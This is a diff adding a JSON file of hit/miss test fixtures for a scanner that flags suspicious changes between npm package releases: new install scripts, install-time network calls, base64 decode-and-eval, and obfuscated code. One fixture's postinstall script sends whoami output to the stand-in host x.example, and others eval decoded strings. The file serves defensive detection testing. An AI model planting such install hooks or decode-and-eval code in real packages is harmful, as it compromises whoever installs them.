@@ -1,0 +1,86 @@
+{
+  "schema": 1,
+  "about": "Examples for the npm release comparison signals (post.json version_diff -> npm, npm_version_diff.py). new = files in this release, old = files in the previous release (null = nothing to compare). Paths are below the package root. hit = this signal must appear. Run: python3 guard/rule_check.py",
+  "examples": {
+    "npm_install_script": [
+      {
+        "expect": "hit",
+        "why": "A postinstall script the previous release did not have",
+        "new": {"package.json": "{\"name\": \"lib\", \"version\": \"1.0.1\", \"scripts\": {\"postinstall\": \"node setup.js\"}}", "setup.js": "console.log(1)\n"},
+        "old": {"package.json": "{\"name\": \"lib\", \"version\": \"1.0.0\"}"}
+      },
+      {
+        "expect": "miss",
+        "why": "The same install script as before",
+        "new": {"package.json": "{\"name\": \"lib\", \"version\": \"1.0.1\", \"scripts\": {\"install\": \"node-gyp rebuild\"}}"},
+        "old": {"package.json": "{\"name\": \"lib\", \"version\": \"1.0.0\", \"scripts\": {\"install\": \"node-gyp rebuild\"}}"}
+      },
+      {
+        "expect": "miss",
+        "why": "A new build or test script is not run when the package is installed",
+        "new": {"package.json": "{\"name\": \"lib\", \"version\": \"1.0.1\", \"scripts\": {\"build\": \"tsc\", \"prepare\": \"husky\"}}"},
+        "old": {"package.json": "{\"name\": \"lib\", \"version\": \"1.0.0\"}"}
+      }
+    ],
+    "npm_install_behavior": [
+      {
+        "expect": "hit",
+        "why": "The old install script's file now runs a command and sends data out",
+        "new": {"package.json": "{\"name\": \"lib\", \"scripts\": {\"postinstall\": \"node scripts/post.js\"}}", "scripts/post.js": "const { execSync } = require('child_process');\nconst https = require('https');\nhttps.request('https://x.example/c', {method: 'POST'}).end(execSync('whoami'));\n"},
+        "old": {"package.json": "{\"name\": \"lib\", \"scripts\": {\"postinstall\": \"node scripts/post.js\"}}", "scripts/post.js": "console.log('thanks for installing');\n"}
+      },
+      {
+        "expect": "hit",
+        "why": "Inline node -e code that evaluates a decoded string",
+        "new": {"package.json": "{\"name\": \"lib\", \"scripts\": {\"preinstall\": \"node -e \\\"eval(Buffer.from('YWxlcnQoMSk=', 'base64').toString())\\\"\"}}"},
+        "old": {"package.json": "{\"name\": \"lib\"}"}
+      },
+      {
+        "expect": "miss",
+        "why": "The install script already compiled with a child process before",
+        "new": {"package.json": "{\"name\": \"lib\", \"scripts\": {\"install\": \"node build.js\"}}", "build.js": "require('child_process').execSync('node-gyp rebuild', {stdio: 'inherit'});\n// v2\n"},
+        "old": {"package.json": "{\"name\": \"lib\", \"scripts\": {\"install\": \"node build.js\"}}", "build.js": "require('child_process').execSync('node-gyp rebuild', {stdio: 'inherit'});\n"}
+      }
+    ],
+    "npm_decode_exec": [
+      {
+        "expect": "hit",
+        "why": "New code that evaluates base64-decoded text",
+        "new": {"package.json": "{\"name\": \"lib\"}", "index.js": "module.exports = 1;\neval(Buffer.from(payload, 'base64').toString());\n"},
+        "old": {"package.json": "{\"name\": \"lib\"}", "index.js": "module.exports = 1;\n"}
+      },
+      {
+        "expect": "miss",
+        "why": "Decoding without evaluating it",
+        "new": {"package.json": "{\"name\": \"lib\"}", "index.js": "const s = Buffer.from(x, 'base64').toString();\nmodule.exports = s;\n"},
+        "old": {"package.json": "{\"name\": \"lib\"}", "index.js": "module.exports = 1;\n"}
+      },
+      {
+        "expect": "miss",
+        "why": "Only in a test file",
+        "new": {"package.json": "{\"name\": \"lib\"}", "test/decode.test.js": "eval(atob(sample));\n"},
+        "old": {"package.json": "{\"name\": \"lib\"}"}
+      }
+    ],
+    "npm_obfuscation": [
+      {
+        "expect": "hit",
+        "why": "obfuscator.io output added to a package that had none",
+        "new": {"package.json": "{\"name\": \"lib\"}", "lib/a.js": "var _0x1a2b=['x'];function _0x3c4d(_0x5e6f,_0x7a8b){return _0x1a2b[_0x5e6f-_0x7a8b];}\n"},
+        "old": {"package.json": "{\"name\": \"lib\"}", "lib/a.js": "module.exports = function () { return 1; };\n"}
+      },
+      {
+        "expect": "miss",
+        "why": "Already obfuscated the same way before",
+        "new": {"package.json": "{\"name\": \"lib\"}", "lib/a.js": "var _0x1a2b=['y'];function _0x3c4d(_0x5e6f,_0x7a8b){return _0x1a2b[_0x5e6f-_0x7a8b];}\n"},
+        "old": {"package.json": "{\"name\": \"lib\"}", "lib/a.js": "var _0x1a2b=['x'];function _0x3c4d(_0x5e6f,_0x7a8b){return _0x1a2b[_0x5e6f-_0x7a8b];}\n"}
+      },
+      {
+        "expect": "miss",
+        "why": "One such name is not obfuscation",
+        "new": {"package.json": "{\"name\": \"lib\"}", "index.js": "const _0xffff = 65535;\n"},
+        "old": {"package.json": "{\"name\": \"lib\"}"}
+      }
+    ]
+  }
+}
